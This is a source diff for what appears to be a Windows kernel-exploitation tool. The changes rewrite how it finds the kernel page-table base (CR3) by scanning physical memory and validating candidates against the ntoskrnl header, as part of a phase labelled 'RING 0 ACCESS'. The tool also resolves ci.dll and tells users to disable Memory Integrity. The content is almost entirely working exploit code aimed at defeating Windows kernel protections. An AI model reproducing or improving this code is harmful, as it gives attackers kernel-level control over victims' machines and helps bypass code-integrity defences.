@@ -393,14 +393,100 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
 
 static ULONG_PTR g_DTB = 0;
 
+/*
+ * Translate a VA through a candidate PML4 table (no global DTB needed).
+ * Returns physical address or 0 on failure.
+ */
+static ULONG_PTR TryTranslateVA(ULONG_PTR cr3, ULONG_PTR va)
+{
+    ULONG_PTR e;
+
+    /* PML4E */
+    if (!PhysRead(cr3 + ((va >> 39) & 0x1FF) * 8, &e, 8) || !(e & 1))
+        return 0;
+    /* PDPTE */
+    ULONG_PTR pdpt = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pdpt + ((va >> 30) & 0x1FF) * 8, &e, 8) || !(e & 1))
+        return 0;
+    if (e & 0x80) return (e & 0x000FFFFFC0000000ULL) + (va & 0x3FFFFFFF);
+    /* PDE */
+    ULONG_PTR pd = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pd + ((va >> 21) & 0x1FF) * 8, &e, 8) || !(e & 1))
+        return 0;
+    if (e & 0x80) return (e & 0x000FFFFFFFE00000ULL) + (va & 0x1FFFFF);
+    /* PTE */
+    ULONG_PTR pt = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pt + ((va >> 12) & 0x1FF) * 8, &e, 8) || !(e & 1))
+        return 0;
+    return (e & 0x000FFFFFFFFFF000ULL) + (va & 0xFFF);
+}
+
+/*
+ * Validate a CR3 candidate by translating ntoskrnl base VA and checking
+ * for the MZ header at the resulting physical address.
+ */
+static BOOL ValidateCR3(ULONG_PTR cr3, ULONG_PTR ntBase)
+{
+    ULONG_PTR pa = TryTranslateVA(cr3, ntBase);
+    if (!pa) return FALSE;
+
+    USHORT magic = 0;
+    if (!PhysRead(pa, &magic, 2)) return FALSE;
+    return (magic == 0x5A4D); /* 'MZ' */
+}
+
+/*
+ * FindDTB — brute-force CR3 discovery for Windows 11 KVAS.
+ *
+ * Windows 11 KVAS removes PML4 self-referencing entries, so the classic
+ * scan no longer works. Instead we:
+ *   1. Get ntoskrnl.exe base VA from NtQuerySystemInformation (user-mode)
+ *   2. Scan physical memory for pages that look like valid PML4 tables
+ *      (kernel half entries 256-511 with enough Present entries)
+ *   3. For each candidate, translate ntoskrnl VA through the PML4
+ *   4. If the physical page at the result contains 'MZ' → valid CR3
+ */
 static ULONG_PTR FindDTB(void)
 {
-    UCHAR buf[0x1000];
+    /* Get ntoskrnl base from user mode — needed for CR3 validation */
+    pNtQuerySystemInformation NtQSI = (pNtQuerySystemInformation)
+        GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtQuerySystemInformation");
+    ULONG needed = 0;
+    NtQSI(SystemModuleInformation, NULL, 0, &needed);
+    RTL_PROCESS_MODULES *mods = (RTL_PROCESS_MODULES *)malloc(needed);
+    ULONG_PTR ntBase = 0;
+    if (mods) {
+        if (NtQSI(SystemModuleInformation, mods, needed, &needed) == 0) {
+            for (ULONG i = 0; i < mods->NumberOfModules; i++) {
+                PCHAR name = (PCHAR)(mods->Modules[i].FullPathName +
+                    mods->Modules[i].OffsetToFileName);
+                if (_stricmp(name, "ntoskrnl.exe") == 0 ||
+                    _stricmp(name, "ntkrnlmp.exe") == 0 ||
+                    _stricmp(name, "ntkrnlpa.exe") == 0 ||
+                    _stricmp(name, "ntkrpamp.exe") == 0) {
+                    ntBase = (ULONG_PTR)mods->Modules[i].ImageBase;
+                    break;
+                }
+            }
+        }
+        free(mods);
+    }
 
-    /* Scan physical memory in multiple ranges.
-       Windows 11 24H2+ may place EPROCESS higher than 32MB. */
+    if (!ntBase) {
+        LogFail("Cannot resolve ntoskrnl.exe base address");
+        return 0;
+    }
+    LogInfo("ntoskrnl VA for validation: 0x%llX", (unsigned long long)ntBase);
+
+    /*
+     * Scan physical memory for valid PML4 tables.
+     * A valid kernel PML4 has 20+ present entries in the upper half (256-511).
+     * We scan page-by-page and treat each page as a potential PML4.
+     */
+    UCHAR pml4[0x1000];
+
     static const struct { ULONG_PTR start; ULONG_PTR end; } ranges[] = {
-        { 0x100000,   0x2000000  },  /* 1MB - 32MB  (classic) */
+        { 0x100000,   0x2000000  },  /* 1MB - 32MB  (most common) */
         { 0x2000000,  0x8000000  },  /* 32MB - 128MB */
         { 0x8000000,  0x20000000 },  /* 128MB - 512MB */
     };
@@ -409,57 +495,59 @@ static ULONG_PTR FindDTB(void)
         LogInfo("DTB scan range %d: 0x%llX - 0x%llX",
             r + 1, ranges[r].start, ranges[r].end);
 
-        for (ULONG_PTR addr = ranges[r].start; addr < ranges[r].end; addr += 0x1000) {
-            if (!PhysRead(addr, buf, 0x1000)) continue;
+        for (ULONG_PTR addr = ranges[r].start; addr < ranges[r].end;
+             addr += 0x1000) {
+            if (!PhysRead(addr, pml4, 0x1000)) continue;
 
-            /* Look for EPROCESS.DirectoryTableBase at multiple offsets.
-               Offset 0x28 is standard, but some builds use 0x28 or vary. */
-            static const ULONG dtbOffsets[] = { 0x28 };
+            /* Count valid kernel-half PML4 entries */
+            int validKern = 0;
+            for (int i = 256; i < 512; i++) {
+                ULONG_PTR e = ((PULONG_PTR)pml4)[i];
+                if ((e & 1) && (e & 0x000FFFFFFFFFF000ULL) != 0)
+                    validKern++;
+            }
+            if (validKern < 20) continue;
 
-            for (int d = 0; d < 1; d++) {
-                for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
-                    if (off + dtbOffsets[d] + 8 > 0x1000) continue;
-                    ULONG_PTR c = *(PULONG_PTR)(buf + off + dtbOffsets[d]);
-                    if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
+            /* User-half should be mostly empty for System process */
+            int validUser = 0;
+            for (int i = 0; i < 256; i++) {
+                ULONG_PTR e = ((PULONG_PTR)pml4)[i];
+                if (e & 1) validUser++;
+            }
+            if (validUser > 5) continue;
 
-                    UCHAR pml4[0x1000];
-                    if (!PhysRead(c, pml4, 0x1000)) continue;
-
-                    /* Check for self-referencing PML4 entry in kernel half */
-                    for (int i = 256; i < 512; i++) {
-                        ULONG_PTR e = ((PULONG_PTR)pml4)[i];
-                        if ((e & 0x000FFFFFFFFFF000ULL) == c && (e & 1)) {
-                            LogOk("DTB found: 0x%llX (range %d, phys 0x%llX+0x%X)",
-                                c, r + 1, addr, off);
-                            return c;
-                        }
-                    }
-                }
+            /* Candidate PML4 — validate by translating ntoskrnl VA */
+            if (ValidateCR3(addr, ntBase)) {
+                LogOk("DTB found: 0x%llX (range %d, %d kern entries)",
+                    (unsigned long long)addr, r + 1, validKern);
+                return addr;
             }
         }
     }
 
-    /* Fallback: try to read CR3 from low-memory KPCR area */
-    LogWarn("PML4 self-ref scan failed, trying KPCR fallback...");
-    for (ULONG_PTR addr = 0x1000; addr < 0x100000; addr += 0x1000) {
-        if (!PhysRead(addr, buf, 0x1000)) continue;
-        for (ULONG off = 0; off < 0x1000 - 8; off += 8) {
-            ULONG_PTR c = *(PULONG_PTR)(buf + off);
-            if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
-            UCHAR pml4[0x1000];
-            if (!PhysRead(c, pml4, 0x1000)) continue;
-            int valid = 0;
-            for (int i = 256; i < 512; i++) {
-                ULONG_PTR e = ((PULONG_PTR)pml4)[i];
-                if (e & 1) valid++;
-            }
-            if (valid > 20) {
-                for (int i = 256; i < 512; i++) {
-                    ULONG_PTR e = ((PULONG_PTR)pml4)[i];
-                    if ((e & 0x000FFFFFFFFFF000ULL) == c && (e & 1)) {
-                        LogOk("DTB found via KPCR fallback: 0x%llX", c);
-                        return c;
-                    }
+    /*
+     * Fallback: scan for CR3 values stored in EPROCESS structures.
+     * EPROCESS.DirectoryTableBase is at offset 0x28.
+     * We scan low memory where the System EPROCESS often lives.
+     */
+    LogWarn("Direct PML4 scan failed, trying EPROCESS DTB extraction...");
+
+    UCHAR buf[0x1000];
+    for (int r = 0; r < 3; r++) {
+        for (ULONG_PTR addr = ranges[r].start; addr < ranges[r].end;
+             addr += 0x1000) {
+            if (!PhysRead(addr, buf, 0x1000)) continue;
+
+            for (ULONG off = 0; off + 0x200 < 0x1000; off += 8) {
+                ULONG_PTR c = *(PULONG_PTR)(buf + off + 0x28);
+                if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
+
+                /* Avoid re-testing pages we already tried as direct PML4 */
+                if (ValidateCR3(c, ntBase)) {
+                    LogOk("DTB found via EPROCESS: 0x%llX (phys 0x%llX+0x%X)",
+                        (unsigned long long)c,
+                        (unsigned long long)addr, off);
+                    return c;
                 }
             }
         }
@@ -1015,14 +1103,6 @@ int wmain(int argc, wchar_t *argv[])
     /* ======== PHASE 2: Kernel access ======== */
     printf(CLR_CYAN "\n  --- PHASE 2: RING 0 ACCESS ---\n\n" CLR_RESET);
 
-    LogInfo("Walking PML4 page tables for DTB (CR3)...");
-    g_DTB = FindDTB();
-    if (!g_DTB) {
-        LogFail("Cannot find page directory base");
-        goto cleanup;
-    }
-    LogOk("DTB: 0x%llX", (unsigned long long)g_DTB);
-
     LogInfo("Resolving kernel module bases...");
     FindModuleBases();
     if (!g_NtBase) {
@@ -1030,6 +1110,16 @@ int wmain(int argc, wchar_t *argv[])
         goto cleanup;
     }
     LogOk("ntoskrnl.exe @ 0x%llX", (unsigned long long)g_NtBase);
+
+    LogInfo("Scanning for DTB (CR3) via brute-force validation...");
+    g_DTB = FindDTB();
+    if (!g_DTB) {
+        LogFail("Cannot find page directory base");
+        LogWarn("Pastikan Memory Integrity (Core Isolation) sudah OFF");
+        LogWarn("Settings > Privacy & Security > Windows Security > Device Security");
+        goto cleanup;
+    }
+    LogOk("DTB: 0x%llX", (unsigned long long)g_DTB);
 
     if (g_CiBase)
         LogOk("ci.dll @ 0x%llX", (unsigned long long)g_CiBase);
